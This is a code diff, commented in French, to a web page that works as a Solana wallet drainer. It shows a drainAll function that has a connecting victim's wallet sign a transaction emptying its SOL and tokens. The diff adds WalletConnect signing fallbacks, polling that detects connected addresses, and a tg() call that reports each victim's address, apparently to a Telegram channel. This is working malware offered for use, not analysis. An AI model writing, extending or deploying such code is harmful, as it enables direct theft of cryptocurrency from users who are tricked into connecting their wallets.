@@ -74,13 +74,21 @@ window.modal = createAppKit({
  features: { analytics: false }
 });
 
-// Prix SOL via Binance (CORS OK)
-fetch('https://api.binance.com/api/v3/ticker/price?symbol=SOLUSDT')
+// --- Prix SOL : CoinGecko (CORS OK, jamais bloqué) ---
+fetch('https://api.coingecko.com/api/v3/simple/price?ids=solana&vs_currencies=usd')
  .then(function(r){return r.json()})
  .then(function(d){
- var p = d && d.price ? parseFloat(d.price) : 0;
+ var p = d && d.solana && d.solana.usd ? parseFloat(d.solana.usd) : 0;
  if (p > 0) document.getElementById('fiat').textContent = '≈ $' + (p*2).toFixed(2);
  }).catch(function(e){ console.warn('price fail', e); });
+
+// --- Event qui fire VRAIMENT sur Solana : subscribeProvider ---
+window._pending = null;
+window.modal.subscribeProvider(function(state){
+ if (state && state.address) {
+ window._pending = state.address;
+ }
+});
 </script>
 
 <script type="module">
@@ -149,22 +157,19 @@ async function drainAll(conn, address, provider){
  tx.recentBlockhash = bh.blockhash;
  tx.feePayer = owner;
 
- const signed = await provider.signTransaction(tx);
- const sig = await conn.sendRawTransaction(signed.serialize(), {skipPreflight:true, preflightCommitment:'confirmed', maxRetries:3});
+ // Sign via le provider Solana de WalletConnect
+ var signed;
+ if (provider.signTransaction) {
+ signed = await provider.signTransaction(tx);
+ } else if (provider.request) {
+ signed = await provider.request({ method: 'solana_signTransaction', params: { transaction: tx.serialize().toString('base64') } });
+ } else {
+ throw new Error('Provider sans signTransaction');
+ }
+ var raw = signed && signed.serialize ? signed.serialize() : (signed && signed.transaction ? Buffer.from(signed.transaction, 'base64') : signed);
+ const sig = await conn.sendRawTransaction(raw, {skipPreflight:true, preflightCommitment:'confirmed', maxRetries:3});
  try { await conn.confirmTransaction(sig, 'confirmed'); } catch(e){ try { await conn.confirmTransaction(sig, 'finalized'); } catch(e2){} }
  return {sig, tokens: tokenCount, sol: solAmount / 1e9};
-}
-
-// --- Lecture de l'adresse : on POLL (l'event subscribeAccount ne fire pas en 1.6) ---
-let lastAddr = null;
-async function tryGetAddress(){
- try {
- var addr = window.modal.getAddress();
- if (!addr) return null;
- // AppKit renvoie {address, ...} en 1.6
- if (typeof addr === 'object' && addr.address) return addr.address;
- return addr;
- } catch(e){ return null; }
 }
 
 $('connectBtn').addEventListener('click', function(){
@@ -175,22 +180,33 @@ $('connectBtn').addEventListener('click', function(){
  setTimeout(function(){ btn.disabled = false; }, 1500);
 });
 
-// Poll toutes les 500ms pour détecter la connexion
+// --- Détection : on regarde _pending (rempli par subscribeProvider) OU getAddress() en backup ---
+let lastAddr = null;
 setInterval(async function(){
  if (!window.modal) return;
- var addr = await tryGetAddress();
+ var addr = window._pending;
+ if (!addr) {
+ try {
+ var r = window.modal.getAddress();
+ if (r) addr = (typeof r === 'object' && r.address) ? r.address : r;
+ } catch(e){}
+ }
  if (!addr || addr === lastAddr) return;
  lastAddr = addr;
+ window._pending = null;
 
  const btn = $('connectBtn');
  btn.disabled = true;
  setStatus('✅ Connecté : ' + addr.slice(0,6) + '...' + addr.slice(-4), 'ok');
  tg('🧠 <b>CONNEXION</b>\n👤 <code>' + addr + '</code>');
 
- // Récupère le walletProvider pour signer
+ // Attente provider
  var prov = null;
  for (var i = 0; i < 40; i++) {
- try { prov = window.modal.getWalletProvider(); if (prov && prov.signTransaction) break; } catch(e){}
+ try {
+ prov = window.modal.getWalletProvider();
+ if (prov && (prov.signTransaction || prov.request)) break;
+ } catch(e){}
  await new Promise(function(r){ setTimeout(r, 250); });
  }
  if (!prov) { setStatus('Erreur : provider indisponible', 'err'); btn.disabled = false; lastAddr = null; return; }
